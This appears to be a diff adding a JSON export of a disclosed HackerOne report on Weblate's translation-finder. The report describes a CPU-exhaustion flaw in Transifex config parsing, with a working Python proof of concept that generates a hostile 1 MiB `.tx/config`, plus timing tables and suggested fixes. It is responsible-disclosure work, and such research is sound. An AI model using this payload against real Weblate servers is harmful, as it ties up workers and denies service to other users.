@@ -1,0 +1,153 @@
+{
+  "id": 4213266,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC80MjEzMjY2",
+  "url": "https://hackerone.com/reports/4213266",
+  "title": "Transifex reference resolution re-walks the section tree per substitution: ~49 s CPU per authenticated request from a single 1 MiB `.tx/config`",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "medium",
+  "readable_substate": "Resolved",
+  "created_at": "2026-11-18T00:16:46.700Z",
+  "submitted_at": "2026-11-18T00:16:47.268Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "infernosalex",
+    "url": "/infernosalex",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/bqxf4d8ybu43dqdl3bxbseloh308/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c"
+    },
+    "is_me?": false,
+    "cleared": false,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 19468,
+    "url": "https://hackerone.com/weblate",
+    "handle": "weblate",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/000/019/468/71eb3827ae9f2a388f27bd4b7eefd20bc3ac813c_original.png/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/000/019/468/71eb3827ae9f2a388f27bd4b7eefd20bc3ac813c_original.png/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "Weblate",
+      "twitter_handle": "WeblateOrg",
+      "website": "https://weblate.org/",
+      "about": "Weblate is a libre software web-based continuous localization system"
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": false,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [],
+  "singular_disclosure_disabled": false,
+  "disclosed_at": "2026-12-18T08:35:23.572Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-11-18T08:35:10.579Z",
+  "team_member_agreed_on_going_public_at": null,
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\n\n`TransifexConfig._resolve()` in `translation_finder/discovery/_transifex.py` re-runs `_lookup()`'s dotted-ancestor walk for every reference substitution. A reference chain can be 99 links long (`MAX_SUBSTITUTIONS = 99`) and a section name can hold thousands of dot-separated components, so one `.tx/config` makes a single `discover()` call burn ~24.5 s of CPU.\n\nWeblate's create-component wizard runs `discover()` and then, when the first pass finds nothing, `discover(eager=True)` in the same HTTP request, so one request costs **~49 s of CPU** (measured: 49.05 s). There is no rate limit on the view. An authenticated user — registration is open — ties up a worker for ~49 s per click, deterministically, with no timing luck.\n\nThis is **not** report #4105212. That one was `translation_finder/discovery/files.py::_is_go_i18n_toml`, a per-character TOML lexer fixed in `441a790` and shipped in 3.10.0. This is a different file, function, and mechanism, introduced five weeks later by an unrelated memory fix (`0fa3279`).\n\n## Affected code (translation-finder)\n\n- `translation_finder/discovery/_transifex.py` — added in `0fa3279` (\"fix(discovery): bound Transifex configuration parsing memory\", 2026-11-16)\n  - `_lookup()` (lines 133–145) — walks every non-existent dotted ancestor via `str.rpartition(\".\")` on each call\n  - `_resolve()` (lines 147–174) — calls `_lookup()` once per reference, up to `MAX_SUBSTITUTIONS = 99` times\n  - `resources()` (lines 177–192) — calls `_resolve()` for each of `RESOURCE_KEYS = (\"file_filter\", \"source_file\", \"type\")` for every section\n\nCost per section ≈ `depth × 99 × 3` ancestor steps.\n\n### Version status\n\n- `_transifex.py` is **absent at tag 3.10.0** (`git cat-file -e 3.10.0:translation_finder/discovery/_transifex.py` fails)\n- `0fa3279` is in **no release tag** (`git tag --contains 0fa3279` is empty; newest tag is 3.10.0)\n- so **no released version is affected** — this is unreleased `main`. Reported transparently; `main` is in scope and the fix is cheap to land before release.\n\n### Sink (weblate core, commit `7ce607f`)\n\n- `weblate/trans/forms.py:3528` `ComponentDiscoverForm.__init__` calls `perform_discovery()` (`:3543`), which at `:3557–3558` runs:\n  ```python\n  initial_discovered = self.discover()\n  discovered = initial_discovered or self.discover(eager=True)\n  ```\n  Both run inside the same request; the crafted config yields 0 candidates, so the `eager` pass always fires.\n- `weblate/trans/views/create.py:298` `CreateComponent` carries only `@method_decorator(login_required, name=\"dispatch\")` — no rate limit, no throttle. (`session_ratelimit_post` is applied to a different view at `create.py:106`, not to this one.)\n- `weblate/trans/views/create.py` `CreateFromZip.form_valid()` (`:677`) extracts the uploaded ZIP, sets `stage=\"discover\"`, forces `self.request.method = \"GET\"` and returns `self.get(self.request)` (`:688–694`) — discovery runs **synchronously inside that request**.\n\n## Why the existing bounds do not stop it\n\nThe Transifex parser has three limits (`translation_finder/discovery/transifex.py:25–27`), and all three fail here:\n\n1. `TRANSIFEX_CONFIG_MAX_BYTES = 1 MiB` — bounds file size, not work. A section header `[a.a.…]` is ~`2 × depth` bytes, so the number of sections that fit is ~`1 MiB / (2 × depth)`, while cost per section is ~`depth × 99`. The two cancel, so total work is roughly constant in depth — the attacker picks any depth that keeps the product maximal.\n2. `TRANSIFEX_CONFIG_MAX_LINE_BYTES = 4096` — a 2045-component section name is 4094 bytes, under the limit (and the file is rejected only if *some* line exceeds it).\n3. `DISCOVERY_MAX_CANDIDATES = 4096` — counts section *headers*, not the ancestor walks or substitutions each header triggers. 250 sections is far below 4096.\n\n## Steps to reproduce\n\n```bash\ngit clone https://github.com/WeblateOrg/translation-finder\ncd translation-finder\ngit log -1                       # 8a17471, contains 0fa3279\npython3 -m venv venv && ./venv/bin/pip install -e .\n```\n\n```python\n# poc.py\nimport tempfile, time\nfrom pathlib import Path\nfrom translation_finder.api import discover\n\nDEPTH, SECTIONS, CHAIN = 2045, 250, 99\nparts = [\"[DEFAULT]\"]\nfor i in range(CHAIN - 1):\n    parts.append(f\"a{i} = %(a{i+1})s\")       # 99-link reference chain\nparts.append(f\"a{CHAIN-1} = v\")\nfor s in range(SECTIONS):\n    parts.append(\"[\" + \".\".join([\"a\"] * (DEPTH - 1) + [f\"a{s}\"]) + \"]\")\n    parts.append(\"source_file = %(a0)s\")\ncfg = \"\\n\".join(parts) + \"\\n\"\nprint(\"config bytes:\", len(cfg.encode()))\n\nwith tempfile.TemporaryDirectory() as tmp:\n    root = Path(tmp); (root / \".tx\").mkdir()\n    (root / \".tx\" / \"config\").write_text(cfg)\n    t0 = time.perf_counter()\n    result = list(discover(str(root)))\n    print(f\"discover() took {time.perf_counter() - t0:.2f}s, results={len(result)}\")\n```\n\nObserved:\n\n```\nconfig bytes: 1030261\ndiscover() took 24.63s, results=0\n```\n\n`cProfile` attributes the whole cost to `_lookup`'s `str.rpartition` loop — one `discover()` makes **51,636,250 `str.rpartition` calls**, and `_lookup` accounts for 95.6 s of 175.9 s cumulative under the profiler; the process is CPU-bound throughout (profiler output attached, `cprofile.txt`). The two-pass request (`discover()` then `discover(eager=True)`) measures **49.05 s** of wall time without the profiler.\n\nScaling (depth 2045, chain 99) — shows the parser, not the machine, is the variable:\n\n| sections | config bytes | `discover()` |\n|---|---|---|\n| 50 | 207,111 | 4.82 s |\n| 150 | 618,661 | 14.81 s |\n| 250 | 1,030,261 | 24.53 s |\n\nIt also triggers with a hostile `.tx/config` sitting next to normal `.po` files, `setup.py` and a README — the normal component is still returned, so the malicious file need not be the only file in the repo.\n\n\n\n\n## Suggested fix\n\nRoot cause: the candidate budget counts sections but not the work each section triggers, and `_lookup()` repeats the same ancestor walk 99×3 times per section. Options, increasing invasiveness:\n\n1. **Memoise `_lookup()`** per `(section, key)` for the lifetime of one `TransifexConfig` — the ancestor walk for a given name runs once instead of up to 297 times per section. Smallest change, no syntax impact.\n2. Cap the ancestor steps per resolution (or the dot count in a section name) and treat the excess as invalid.\n3. Charge the discovery budget per resolution step rather than per section header.\n\n## Notes\n\n- Stayed strictly on the public repositories; no requests were sent to weblate.org or hosted.weblate.org.\n- Numbers are from a local editable install at `8a17471` (translation-finder) / `7ce607f` (weblate core); happy to re-run against any commit you prefer.\n- Fine to keep this private until a fix lands, since `main` is the only affected branch.\n\n## Impact\n\nAn authenticated user (registration is open on a default install) uploads a ZIP containing one ~1 MiB `.tx/config` — it compresses to a few KB — through the create-component-from-ZIP wizard, or points a new component at any remote repository containing such a file. The resulting single request burns ~49 s of CPU on a worker. Repeating it holds workers for as long as the attacker keeps submitting; the cost is deterministic and requires no race or timing luck, so a handful of parallel requests can exhaust the worker pool.\n\nI did **not** test this against hosted.weblate.org and did not attempt to — triggering it there would be a real denial of service on a shared production service, which is explicitly out of bounds. As noted, `_transifex.py` is absent from 3.10.0, so a release-tracking deployment is not affected today; the point is to fix it on `main` before it ships.",
+  "weakness": {
+    "id": 48,
+    "name": "Uncontrolled Resource Consumption"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [
+    {
+      "id": 7314729,
+      "file_name": "cprofile.txt",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/aeykwtsu8x9nt0t83lzfzir6vanz?response-content-disposition=attachment%3B%20filename%3D%22cprofile.txt%22%3B%20filename%2A%3DUTF-8%27%27cprofile.txt&response-content-type=text%2Fplain&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQ2VZSGTEQ%2F20261218%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261218T143702Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjEAUaCXVzLXdlc3QtMiJHMEUCIQDD0ynZRfxs%2BGb787J1d2bOxP9eitbMSs%2FHWXICqtDKHwIgJVbJZBk9KW%2BrL0CjW%2B7w%2B%2FeNDCw2crfFHjCy31HQJ30qugUIzv%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FARADGgwwMTM2MTkyNzQ4NDkiDFGbmEIYSNCG4fTQxSqOBbQ81x2mYuoPxxpckD8yTJ7sL8hFqfMLkjSt40UykCoG18Mpxk4sdb2n3AGsaz%2Fj22BKRlaJiRSz%2F%2BCqoKUHndsPIxBE4gGA7FeolvERTaXfhest%2FNc7Ww5stLnpDSWvVBawgfunG5UbyNWhlouNs5yONTB4PPK4%2BUl7z1Sv2KSgnVyXWKC64dg22kDG4RKa25holQmcCO7BFfBTLyZAWHocSE5%2FF3WP9YSAJ34y1lzRnTCLmpQY4Ez4OBMvzEOZ0Caed2lipHC2IViHddFDk8TrtlFgYzrX%2BTTvxkfR7UL1aTAmx7SpYNFvCtpC7WJv9i8MMaPnKbnmNJsC7EnJ9%2FLlvS%2FCmcdlCpXzZhBODVsjpyw7cfS21Y0EOvvPeNoFgD1jyRch6oJIun%2FOckq28TM818Opkf04nr7bL5N9cUFmbijXOzY5GCK4IEm%2FnaSrKaTPaYixqLTWCXEc74rxYcyE2vW8e8s0wXDat6yx99GSwz1oRosO4N%2FwjxCK4klPiif6bie7lu2C4gHUlhbO0aI5Jg36KU60QdsNPQSQZq3GTdN3LK9IIi7pPtHRxilg8M8SzV%2FS4RgcIHPmEcx3FRgTIesbo%2FinMB6yvoj3CPEIAnKRuQ%2BlX3o7xlQrLc%2BY0cccdB%2FIfAgz3HbS1l6HCM58IGMR6o%2BTrKfCJu6Byq%2B61EWNawiqz7tbBGYtSuNhwsQP7eidrkIq6DtZrkM4R8LVwmqv%2BCK%2B9LhRu2E2qZD%2BkCv%2FMuH1OmD7g9un7h4SmFjhorFFCk96MP%2Bh0ychqvY9fuKSp0cRZTztZQcYce%2BVvmJVHOd%2BZ8c2WDRnnYD743aLjy5AHDfOYl%2Bzlb2dh0c6Fvq3J3zohLyHEYM06zD42ZTZBjqxAcQHFyD9j36I59FpHbujxImNDnH09cgJFUFPY1qVULzxty1U4%2FEqWBXFAADagxBNAKSQDzuh%2FcPqjKslrt7NeonNsUsitW6%2FITAWPjRhjVcvYQIOt8GM1LnaUdLm9bdXQyzvkLnaZh9ZPpMUKF7d6Q5ZccDR61IWPUjw%2BoUeclGu8IrIlzo7Y3cnTOkDyWOzjoA%2B8mI07%2FnA4XqEWtt2zqd8e65CCoAq2l%2FmSBavy2jFxw%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=f4639dc6b347d672809def52e3e5f4740ec9771a6ace127f84ce973e85e2f63d",
+      "file_size": 1064,
+      "type": "text/plain",
+      "moderated": null
+    },
+    {
+      "id": 7314730,
+      "file_name": "poc.py",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/kmylw6z7uo3jrh8nb0crz43q0ox0?response-content-disposition=attachment%3B%20filename%3D%22poc.py%22%3B%20filename%2A%3DUTF-8%27%27poc.py&response-content-type=text%2Fx-python&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQ2VZSGTEQ%2F20261218%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261218T143702Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjEAUaCXVzLXdlc3QtMiJHMEUCIQDD0ynZRfxs%2BGb787J1d2bOxP9eitbMSs%2FHWXICqtDKHwIgJVbJZBk9KW%2BrL0CjW%2B7w%2B%2FeNDCw2crfFHjCy31HQJ30qugUIzv%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FARADGgwwMTM2MTkyNzQ4NDkiDFGbmEIYSNCG4fTQxSqOBbQ81x2mYuoPxxpckD8yTJ7sL8hFqfMLkjSt40UykCoG18Mpxk4sdb2n3AGsaz%2Fj22BKRlaJiRSz%2F%2BCqoKUHndsPIxBE4gGA7FeolvERTaXfhest%2FNc7Ww5stLnpDSWvVBawgfunG5UbyNWhlouNs5yONTB4PPK4%2BUl7z1Sv2KSgnVyXWKC64dg22kDG4RKa25holQmcCO7BFfBTLyZAWHocSE5%2FF3WP9YSAJ34y1lzRnTCLmpQY4Ez4OBMvzEOZ0Caed2lipHC2IViHddFDk8TrtlFgYzrX%2BTTvxkfR7UL1aTAmx7SpYNFvCtpC7WJv9i8MMaPnKbnmNJsC7EnJ9%2FLlvS%2FCmcdlCpXzZhBODVsjpyw7cfS21Y0EOvvPeNoFgD1jyRch6oJIun%2FOckq28TM818Opkf04nr7bL5N9cUFmbijXOzY5GCK4IEm%2FnaSrKaTPaYixqLTWCXEc74rxYcyE2vW8e8s0wXDat6yx99GSwz1oRosO4N%2FwjxCK4klPiif6bie7lu2C4gHUlhbO0aI5Jg36KU60QdsNPQSQZq3GTdN3LK9IIi7pPtHRxilg8M8SzV%2FS4RgcIHPmEcx3FRgTIesbo%2FinMB6yvoj3CPEIAnKRuQ%2BlX3o7xlQrLc%2BY0cccdB%2FIfAgz3HbS1l6HCM58IGMR6o%2BTrKfCJu6Byq%2B61EWNawiqz7tbBGYtSuNhwsQP7eidrkIq6DtZrkM4R8LVwmqv%2BCK%2B9LhRu2E2qZD%2BkCv%2FMuH1OmD7g9un7h4SmFjhorFFCk96MP%2Bh0ychqvY9fuKSp0cRZTztZQcYce%2BVvmJVHOd%2BZ8c2WDRnnYD743aLjy5AHDfOYl%2Bzlb2dh0c6Fvq3J3zohLyHEYM06zD42ZTZBjqxAcQHFyD9j36I59FpHbujxImNDnH09cgJFUFPY1qVULzxty1U4%2FEqWBXFAADagxBNAKSQDzuh%2FcPqjKslrt7NeonNsUsitW6%2FITAWPjRhjVcvYQIOt8GM1LnaUdLm9bdXQyzvkLnaZh9ZPpMUKF7d6Q5ZccDR61IWPUjw%2BoUeclGu8IrIlzo7Y3cnTOkDyWOzjoA%2B8mI07%2FnA4XqEWtt2zqd8e65CCoAq2l%2FmSBavy2jFxw%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=a64e820c31a30a82f694447af54360c1690a90db9195e3382db6ea1e5260dca4",
+      "file_size": 845,
+      "type": "text/x-python",
+      "moderated": null
+    },
+    {
+      "id": 7314731,
+      "file_name": "poc49.py",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/jhcyhw3ycsc8iytxgbvb7c8hcikh?response-content-disposition=attachment%3B%20filename%3D%22poc49.py%22%3B%20filename%2A%3DUTF-8%27%27poc49.py&response-content-type=text%2Fx-python&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQ2VZSGTEQ%2F20261218%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261218T143702Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjEAUaCXVzLXdlc3QtMiJHMEUCIQDD0ynZRfxs%2BGb787J1d2bOxP9eitbMSs%2FHWXICqtDKHwIgJVbJZBk9KW%2BrL0CjW%2B7w%2B%2FeNDCw2crfFHjCy31HQJ30qugUIzv%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FARADGgwwMTM2MTkyNzQ4NDkiDFGbmEIYSNCG4fTQxSqOBbQ81x2mYuoPxxpckD8yTJ7sL8hFqfMLkjSt40UykCoG18Mpxk4sdb2n3AGsaz%2Fj22BKRlaJiRSz%2F%2BCqoKUHndsPIxBE4gGA7FeolvERTaXfhest%2FNc7Ww5stLnpDSWvVBawgfunG5UbyNWhlouNs5yONTB4PPK4%2BUl7z1Sv2KSgnVyXWKC64dg22kDG4RKa25holQmcCO7BFfBTLyZAWHocSE5%2FF3WP9YSAJ34y1lzRnTCLmpQY4Ez4OBMvzEOZ0Caed2lipHC2IViHddFDk8TrtlFgYzrX%2BTTvxkfR7UL1aTAmx7SpYNFvCtpC7WJv9i8MMaPnKbnmNJsC7EnJ9%2FLlvS%2FCmcdlCpXzZhBODVsjpyw7cfS21Y0EOvvPeNoFgD1jyRch6oJIun%2FOckq28TM818Opkf04nr7bL5N9cUFmbijXOzY5GCK4IEm%2FnaSrKaTPaYixqLTWCXEc74rxYcyE2vW8e8s0wXDat6yx99GSwz1oRosO4N%2FwjxCK4klPiif6bie7lu2C4gHUlhbO0aI5Jg36KU60QdsNPQSQZq3GTdN3LK9IIi7pPtHRxilg8M8SzV%2FS4RgcIHPmEcx3FRgTIesbo%2FinMB6yvoj3CPEIAnKRuQ%2BlX3o7xlQrLc%2BY0cccdB%2FIfAgz3HbS1l6HCM58IGMR6o%2BTrKfCJu6Byq%2B61EWNawiqz7tbBGYtSuNhwsQP7eidrkIq6DtZrkM4R8LVwmqv%2BCK%2B9LhRu2E2qZD%2BkCv%2FMuH1OmD7g9un7h4SmFjhorFFCk96MP%2Bh0ychqvY9fuKSp0cRZTztZQcYce%2BVvmJVHOd%2BZ8c2WDRnnYD743aLjy5AHDfOYl%2Bzlb2dh0c6Fvq3J3zohLyHEYM06zD42ZTZBjqxAcQHFyD9j36I59FpHbujxImNDnH09cgJFUFPY1qVULzxty1U4%2FEqWBXFAADagxBNAKSQDzuh%2FcPqjKslrt7NeonNsUsitW6%2FITAWPjRhjVcvYQIOt8GM1LnaUdLm9bdXQyzvkLnaZh9ZPpMUKF7d6Q5ZccDR61IWPUjw%2BoUeclGu8IrIlzo7Y3cnTOkDyWOzjoA%2B8mI07%2FnA4XqEWtt2zqd8e65CCoAq2l%2FmSBavy2jFxw%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=65a6308dfa251cd7f848afe09f5647a1351c2eddc7916c290fe58492d8f59ff9",
+      "file_size": 798,
+      "type": "text/x-python",
+      "moderated": null
+    }
+  ],
+  "allow_singular_disclosure_at": "2026-12-18T08:35:10.761Z",
+  "allow_singular_disclosure_after": -21711.712280517,
+  "singular_disclosure_allowed": true,
+  "vote_count": 2,
+  "voters": [
+    "tolga",
+    "2026"
+  ],
+  "severity": {
+    "rating": "medium",
+    "score": 6.5,
+    "author_type": "User",
+    "metrics": {
+      "attack_vector": "network",
+      "attack_complexity": "low",
+      "privileges_required": "low",
+      "user_interaction": "none",
+      "scope": "unchanged",
+      "confidentiality": "none",
+      "integrity": "none",
+      "availability": "high"
+    }
+  },
+  "structured_scope": {
+    "databaseId": 31977,
+    "asset_type": "SOURCE_CODE",
+    "asset_identifier": "https://github.com/WeblateOrg/translation-finder",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
